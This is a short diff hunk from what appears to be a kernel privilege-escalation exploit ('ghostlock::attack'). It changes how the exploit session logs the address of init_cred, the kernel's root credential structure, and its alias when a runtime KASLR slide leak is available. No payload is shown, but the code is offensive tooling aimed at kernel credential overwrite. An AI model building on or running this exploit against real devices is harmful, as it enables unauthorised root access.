@@ -78,10 +78,17 @@ namespace ghostlock::attack {
         pr_info("soc: %s; kernel_phys_load=0x%llx\n",
                 session::g_exploit_session.addresses.soc_name(&session::g_exploit_session.profile),
                 (unsigned long long) session::g_exploit_session.addresses.phys_load());
-        pr_info("init_cred image=%016zx alias=%016zx\n",
-                (size_t) session::g_exploit_session.addresses.init_cred_image_addr(),
-                (size_t) session::g_exploit_session.addresses.data_alias(
-                    session::g_exploit_session.addresses.init_cred_image_addr()));
+        if (session::g_exploit_session.profile.has_slide_leak()) {
+            /* The pre-W1 trace leak commits the runtime slide before any
+             * image-relative write; the corrected alias is logged there. */
+            pr_info("init_cred image=%016zx alias=pending-slide-leak\n",
+                    (size_t) session::g_exploit_session.addresses.init_cred_image_addr());
+        } else {
+            pr_info("init_cred image=%016zx alias=%016zx\n",
+                    (size_t) session::g_exploit_session.addresses.init_cred_image_addr(),
+                    (size_t) session::g_exploit_session.addresses.data_alias(
+                        session::g_exploit_session.addresses.init_cred_image_addr()));
+        }
     }
 
     void install_profile(const profile::kernel_offsets &decoded) {
